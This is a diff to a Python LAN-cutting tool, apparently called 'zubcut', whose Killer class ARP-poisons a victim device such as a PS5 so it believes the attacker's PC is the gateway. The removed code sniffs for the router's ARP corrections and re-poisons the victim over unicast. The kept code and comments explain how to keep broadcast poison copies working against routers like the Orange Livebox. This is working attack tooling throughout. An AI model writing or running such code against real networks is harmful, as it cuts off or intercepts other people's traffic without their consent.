@@ -663,22 +663,6 @@ class Killer:
             return mac
         return good_mac(getattr(self.iface, 'mac', GLOBAL_MAC) or GLOBAL_MAC)
 
-    def _wired_lan_pc(self) -> bool:
-        """PC NIC is a real Ethernet port on the same switch as the console.
-
-        Wi-Fi and virtual hotspot adapters stay on the broadcast path. A mesh
-        Wi-Fi PC cannot unicast to a router-wired PS5. A cabled PC can, and a
-        broadcast that claims the gateway is this PC is flooded to every port.
-        """
-        name = str(getattr(getattr(self, 'iface', None), 'name', '') or '').lower()
-        if not name or name == 'null':
-            return False
-        if any(tok in name for tok in ('wi-fi', 'wifi', 'wlan', 'wireless', '802.11')):
-            return False
-        if 'local area connection' in name or 'connexion au réseau local' in name:
-            return False
-        return 'ethernet' in name
-
     def _send_packet(self, packet):
         """Send packet using persistent socket, fallback to new socket if needed"""
         sock = self._get_socket()
@@ -1131,17 +1115,6 @@ class Killer:
             seq,
             aggressive=bool(aggressive),
         )
-        if not ics_mode and self._wired_lan_pc():
-            try:
-                threading.Thread(
-                    target=safe_daemon_target(
-                        lambda: self._contest_router_arp(victim, mac, seq)
-                    ),
-                    name='zubcut-wired-arp-contest',
-                    daemon=True,
-                ).start()
-            except Exception:
-                pass
         if not ics_mode and traffic_cut:
             self._apply_traffic_cut_sync(victim)
         if not ics_mode:
@@ -1355,13 +1328,12 @@ class Killer:
         too weak after broadcast removal.
 
         Victim-targeted L2 broadcast copies (pdst/hwdst still this victim only
-        — not a GARP) are for a Wi-Fi PC. Isolation drops STA unicast, so a
-        console on the main router only hears these.
-
-        A PC cabled into the same switch does not send those copies. The
-        switch floods them, every other device learns the gateway is this PC,
-        and a Livebox keeps that entry for minutes. Unicast to the console
-        still lands. ``_contest_router_arp`` answers when the box corrects it.
+        — not a GARP) go out even when this PC is wired. Wi‑Fi isolation drops
+        STA unicast, so a console on the main router only hears these. A wired
+        gateway that keeps answering for its own IP (Orange Livebox) puts the
+        real MAC back over unicast the same way: the PS5 never stays on this
+        PC, party stays up, and the forwarder never sees a red chain. Do not
+        gate these copies on Wi‑Fi.
         """
         src = self._poison_hwsrc()
         # Victim: "router is at PC MAC"
@@ -1404,8 +1376,6 @@ class Killer:
             to_router_req,
             to_router_reply,
         ]
-        if self._wired_lan_pc():
-            return frames
         bcast = 'ff:ff:ff:ff:ff:ff'
         frames.extend(
             [
@@ -1428,89 +1398,6 @@ class Killer:
             ]
         )
         return frames
-
-    def _victim_needs_repoison(self, arp, victim_ip: str, our_mac: str) -> bool:
-        """True when the console asked for the gateway, or the router answered it."""
-        hwsrc = good_mac(getattr(arp, 'hwsrc', '') or '')
-        if hwsrc == good_mac(our_mac):
-            return False
-        router_ip = str((self.router or {}).get('ip') or '').strip()
-        router_mac = good_mac((self.router or {}).get('mac') or '')
-        psrc = str(getattr(arp, 'psrc', '') or '')
-        pdst = str(getattr(arp, 'pdst', '') or '')
-        try:
-            op = int(getattr(arp, 'op', 0) or 0)
-        except (TypeError, ValueError):
-            return False
-        if op == 1 and psrc == victim_ip and pdst == router_ip:
-            return True
-        return bool(
-            op == 2
-            and psrc == router_ip
-            and pdst == victim_ip
-            and router_mac
-            and hwsrc == router_mac
-        )
-
-    def _contest_router_arp(self, victim, mac: str, seq: int) -> None:
-        """On a wired PC, answer the router's correction with unicast only.
-
-        The box replies to the console with the real gateway MAC and the cut
-        drops. Hearing that reply, or the console asking who the gateway is,
-        sends the poison straight back to the console. Nothing is broadcast.
-        """
-        from scapy.all import ARP, AsyncSniffer
-
-        tokens = self._iface_l2_tokens()
-        if not tokens:
-            return
-        src = self._poison_hwsrc()
-        victim_ip = str((victim or {}).get('ip') or '').strip()
-        victim_mac = good_mac((victim or {}).get('mac') or '')
-        if not victim_ip or not mac_address_is_usable(victim_mac):
-            return
-        last = [0.0]
-
-        def _on(pkt) -> None:
-            if mac not in self.killed or self._op_seq.get(mac) != seq:
-                return
-            if not pkt.haslayer(ARP):
-                return
-            if not self._victim_needs_repoison(pkt[ARP], victim_ip, src):
-                return
-            now = monotonic()
-            if now - last[0] < 0.05:
-                return
-            last[0] = now
-            for opcode in (2, 1):
-                self._send_packet(
-                    Ether(src=src, dst=victim_mac)
-                    / ARP(
-                        op=opcode,
-                        psrc=router_ip,
-                        hwsrc=src,
-                        pdst=victim_ip,
-                        hwdst=victim_mac,
-                    )
-                )
-
-        sniffer = None
-        for tok in tokens:
-            try:
-                sniffer = AsyncSniffer(iface=tok, filter='arp', prn=_on, store=False)
-                sniffer.start()
-                break
-            except Exception:
-                sniffer = None
-        try:
-            while mac in self.killed and self._op_seq.get(mac) == seq:
-                sleep(0.2)
-        finally:
-            if sniffer is not None:
-                try:
-                    sniffer.stop()
-                except Exception:
-                    pass
 
     def _poison_arp_now(self, victim, seq=0, repeats=1, delay_s=0.0):
         """Best-effort immediate ARP poison burst; aborts if a newer op supersedes this sequence.
@@ -2180,14 +2067,9 @@ class Killer:
                 sleep(warmup_gap)
                 continue
             # Sleep in short slices so OFF takes effect quickly (avoid UI/backend desync feel).
-            # Wi-Fi steady poison stays at least 1s apart. A 50ms loop reflects our
+            # Steady poison stays at least 1s apart. A 50ms loop reflects our
             # own ARP back onto this PC and black-holes its IPv4 for the whole run.
-            # A cabled PC is not reflecting those frames. 250ms unicast is what
-            # keeps the console on us between the router's corrections.
-            if self._wired_lan_pc():
-                total_wait = 0.25
-            else:
-                total_wait = max(1.0, float(wait_after))
+            total_wait = max(1.0, float(wait_after))
             slept = 0.0
             step = 0.05
             while slept < total_wait:
